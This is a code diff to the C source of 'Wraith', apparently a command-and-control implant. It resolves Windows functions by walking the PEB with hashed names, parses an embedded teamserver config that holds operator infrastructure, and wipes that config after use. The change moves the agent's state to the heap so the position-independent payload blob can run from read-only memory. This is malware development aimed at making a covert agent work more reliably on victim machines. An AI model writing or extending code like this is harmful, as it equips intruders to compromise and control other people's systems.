@@ -1,19 +1,52 @@
 #include <Wraith.h>
 
-SEC_DATA PINSTANCE Instance      = { 0 };
-SEC_DATA INSTANCE   InstanceStruct = { 0 };
+/* inside this file the macro is dropped so the assignments and the
+ * direct accesses compile against the variable itself */
+#undef Instance
 
-/* the baked in config blob. emitted by the teamserver payload builder */
+static PINSTANCE InstancePtr = NULL;
+
+PINSTANCE WraithInstanceGet( VOID )
+{
+    return InstancePtr;
+}
+
+#define Instance InstancePtr
+
+/*!
+ *  the baked in config blob. emitted by the teamserver payload builder.
+ *  stays read only. the working copy lives on the heap so the image
+ *  itself never has to be writable after init
+ */
 SEC_DATA BYTE AgentConfig[] = CONFIG_BYTES;
 
 /*!
  *  entry point. either called by the loader stub straight into the dll
- *  entry or through our own thread started from DllMain.
+ *  entry, through our own thread started from DllMain or at offset zero
+ *  of the flat pic blob.
+ *
+ *  the instance lives on the heap. everything the blob writes after init
+ *  goes to heap memory which keeps the flat pic build running on read
+ *  only mappings
  */
 VOID WraithMain(
     IN PVOID ModuleInst,
     IN PVOID Reserved
 ) {
+    PVOID ( WINAPI *LocalAllocFn ) ( UINT, SIZE_T ) = NULL;
+
+    LocalAllocFn = LdrFunctionAddr( LdrModulePeb( H_MODULE_KERNEL32 ), H_FUNC_LOCALALLOC );
+    if ( ! LocalAllocFn ) {
+        return;
+    }
+
+    Instance = LocalAllocFn( LPTR, sizeof( INSTANCE ) );
+    if ( ! Instance ) {
+        return;
+    }
+
+    CommandsInit();
+
     WraithInit( ModuleInst );
 
     WraithRoutine();
@@ -24,8 +57,6 @@ VOID WraithInit(
 ) {
     PROCESS_BASIC_INFORMATION ProcInfo    = { 0 };
     NTSTATUS                  NtStatus    = 0;
-
-    Instance = & InstanceStruct;
 
     Instance->Teb = NtCurrentTeb();
 
@@ -126,12 +157,22 @@ VOID WraithInit(
  */
 VOID WraithConfig( VOID )
 {
-    PARSER  Parser    = { 0 };
-    UINT32  Length    = 0;
-    PWCHAR  Buffer    = NULL;
-    INT     I         = 0;
+    PARSER  Parser     = { 0 };
+    UINT32  Length     = 0;
+    PWCHAR  Buffer     = NULL;
+    PBYTE   ConfigCopy = NULL;
+    INT     I          = 0;
 
-    ParserNew( & Parser, AgentConfig, sizeof( AgentConfig ) );
+    /* parse from a heap copy. the baked in copy stays read only so the
+     * blob never has to be writable */
+    ConfigCopy = Instance->Win32.LocalAlloc( LPTR, sizeof( AgentConfig ) );
+    if ( ! ConfigCopy ) {
+        return;
+    }
+
+    MemCopy( ConfigCopy, AgentConfig, sizeof( AgentConfig ) );
+
+    ParserNew( & Parser, ConfigCopy, sizeof( AgentConfig ) );
 
     /* core config */
     Instance->Config.Sleeping = ParserGetInt32( & Parser );
@@ -251,10 +292,11 @@ VOID WraithConfig( VOID )
         ParserGetWString( & Parser, & Length );
     }
 
-    ParserDestroy( & Parser );
+    ParserDestroy( &Parser );
 
-    /* wipe the blob. it contains the operator infrastructure */
-    MemZero( AgentConfig, sizeof( AgentConfig ) );
+    /* wipe the working copy. it contains the operator infrastructure */
+    MemZero( ConfigCopy, sizeof( AgentConfig ) );
+    Instance->Win32.LocalFree( ConfigCopy );
 }
 
 /*!
